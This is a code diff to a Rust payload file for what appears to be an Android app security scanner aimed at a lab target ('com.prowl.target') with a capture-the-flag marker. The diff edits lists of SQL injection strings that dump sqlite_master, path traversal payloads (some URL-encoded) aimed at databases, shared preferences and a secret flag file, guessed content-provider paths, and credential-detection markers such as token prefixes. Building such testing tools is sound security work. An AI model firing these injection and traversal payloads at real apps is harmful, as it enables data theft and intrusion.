@@ -158,19 +158,15 @@ pub const INTENT_FLAGS: &[&str] = &[
 ];
 
 pub const SQLI_SELECTION: &[&str] = &[
-    "1=1",
+    "1=1 UNION SELECT name, sql, type, 4 FROM sqlite_master--",
     "1=1) UNION SELECT name, sql, type, 4 FROM sqlite_master--",
-    "1=1 OR 1=1--",
     "title = 'x' OR '1'='1'",
     "1=1;--",
-    "0=1 UNION SELECT 1,2,3,4--",
 ];
 
 pub const SQLI_PROJECTION: &[&str] = &[
     "sql",
-    "* FROM sqlite_master--",
     "name, sql, type, 1 FROM sqlite_master--",
-    "count(*)",
     "(SELECT group_concat(name) FROM sqlite_master)",
     "hex(randomblob(1))",
 ];
@@ -186,22 +182,14 @@ pub const SQL_ERROR_MARKERS: &[&str] = &[
 ];
 
 pub const TRAVERSAL_PAYLOADS: &[&str] = &[
-    "../databases/lab.db",
+    "../secret/flag.txt",
+    "..%2Fsecret%2Fflag.txt",
     "../../databases/lab.db",
     "../../../../data/data/com.prowl.target/databases/lab.db",
-    "..%2F..%2Fdatabases%2Flab.db",
-    "....//....//databases/lab.db",
-    "/data/data/com.prowl.target/shared_prefs/lab.xml",
     "../shared_prefs/lab.xml",
-    "../secret/flag.txt",
-    "%2e%2e/secret/flag.txt",
 ];
 
-pub const PROVIDER_PATHS: &[&str] = &[
-    "", "/", "notes", "note", "notes/1", "notes/0", "files", "file", "config", "settings", "data",
-    "users", "user", "accounts", "secret", "secrets", "keys", "cache", "database", "db", "export",
-    "all",
-];
+pub const PROVIDER_PATHS: &[&str] = &["", "1", "items", "list", "all", "export"];
 
 pub const SECRET_MARKERS: &[&str] = &[
     "password",
@@ -220,7 +208,6 @@ pub const SECRET_MARKERS: &[&str] = &[
     "AIza",
     "ghp_",
     "xox",
-    "PROWL{",
 ];
 
 pub fn long_string(len: usize) -> String {
